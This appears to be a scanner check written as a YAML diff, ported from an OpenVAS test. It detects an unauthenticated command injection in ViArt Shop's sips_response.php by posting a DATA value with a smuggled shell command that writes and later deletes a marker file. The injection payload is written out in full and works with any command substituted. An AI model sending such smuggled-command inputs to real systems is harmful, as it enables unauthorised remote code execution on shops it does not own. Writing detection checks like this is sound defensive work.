@@ -1,0 +1,139 @@
+# ViArt Shop payments/sips_response.php DATA command injection (no CVE)
+#
+# ViArt Shop 4.0.5, 4.0.8 and 4.1 pass the DATA field of payments/sips_response.php
+# to a shell command line (the SIPS payment-gateway response handler), so a value
+# of the form "<path>;<command>" runs <command> as the web server user, with no login.
+#
+# Detection (intrusive, QoD 75): POST DATA=..%2F..%2F..%2F..%2F..%2F;echo NOCTIS$((a*b)) > ./noctis<rand>.txt
+# to <dir>/payments/sips_response.php (a and b random), GET <dir>/payments/noctis<rand>.txt and
+# match the product a*b: only the shell can have computed it. The marker file is a plain text
+# file (never PHP) and is removed again (rm -f) in a second POST. The source check writes a
+# phpinfo() script; the feed writes and deletes an inert marker instead.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_viart_shop_rce_2012_09.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.103578, GPL-2.0-only).
+uid: ccb65352-531d-4200-ae5e-4bdb3462f16b
+name: "ViArt Shop sips_response.php DATA command injection"
+description: |
+  Tests ViArt Shop 4.0.5, 4.0.8 and 4.1 for the unauthenticated command injection in
+  payments/sips_response.php, whose DATA parameter reaches a shell command line. The feed
+  posts a DATA value that ends in a command writing a marker computed by the shell
+  (the product of two random numbers) to a random .txt file in the payments folder, requests that file and
+  reports the vulnerability when the computed marker is in it. The marker file is plain text, never
+  executed, and the feed removes it afterwards. The check runs under the usual shop folders
+  (the web root, /viart, /shop, /store). It writes a small file on the target, so it is intrusive.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [viart, viart-shop, php, command-injection, rce, intrusive, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2012/gb_viart_shop_rce_2012_09.nasl (GPL-2.0-only)
+  - "https://www.viart.com/"
+
+steps:
+  - id: gen-proof
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      let f = "noctis" + rand_hex(6) + ".txt";
+      #{ file: f, want: "NOCTIS" + (a * b),
+         expr: a + "*" + b,
+         inject: "DATA=..%2F..%2F..%2F..%2F..%2F;echo%20NOCTIS$((" + a + "*" + b + "))%20%3E%20./" + f,
+         clean: "DATA=..%2F..%2F..%2F..%2F..%2F;rm%20-f%20./" + f }
+    store_as: sc
+
+  - id: init-hit
+    action: set_var
+    var_name: hit_dir
+    var_value: ""
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/viart", "/shop", "/store"]
+
+  - id: init-fetched
+    action: set_var
+    var_name: fetched
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    path: "{{dir}}/payments/sips_response.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'hit_dir == ""'
+    store_as: gate
+
+  - id: inject
+    action: http_request
+    method: POST
+    path: "{{dir}}/payments/sips_response.php"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{sc.inject}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'hit_dir == "" && gate.status != 0 && gate.status != 404'
+    store_as: inject_r
+
+  - id: fetch-marker
+    action: http_request
+    method: GET
+    path: "{{dir}}/payments/{{sc.file}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'hit_dir == "" && gate.status != 0 && gate.status != 404'
+    store_as: fetched
+
+  - id: check
+    action: script
+    condition: 'hit_dir == "" && gate.status != 0 && gate.status != 404'
+    code: |
+      let b = if type_of(fetched.body) == "string" { fetched.body } else { "" };
+      if fetched.status == 200 && b.contains(sc.want) { if dir == "" { "/" } else { dir } } else { "" }
+    store_as: hit_dir
+
+  # Remove the marker file again (harmless when it was never written).
+  - id: cleanup
+    action: http_request
+    method: POST
+    path: "{{dir}}/payments/sips_response.php"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{sc.clean}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'gate.status != 0 && gate.status != 404 && (hit_dir != "" || fetched.status != 0)'
+    store_as: clean_r
+
+  - id: report
+    action: match
+    source: hit_dir
+    pattern: "^/"
+    on_match:
+      finding:
+        title: "ViArt Shop sips_response.php DATA command injection"
+        description: "An unauthenticated POST to payments/sips_response.php whose DATA value ends in a shell command made the server write a marker computed by the shell (the product of two random numbers) to a file in the payments folder: any command can be run as the web server user. The marker file was removed again."
+        remediation: "Update ViArt Shop to a release that fixes sips_response.php, or remove the payments/sips_response.php script when the SIPS payment gateway is not used."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "install dir {{hit_dir}}: POST payments/sips_response.php with DATA=..;echo NOCTIS$(({{sc.expr}})) > ./{{sc.file}} wrote {{sc.want}} to the file"
+      stop: true
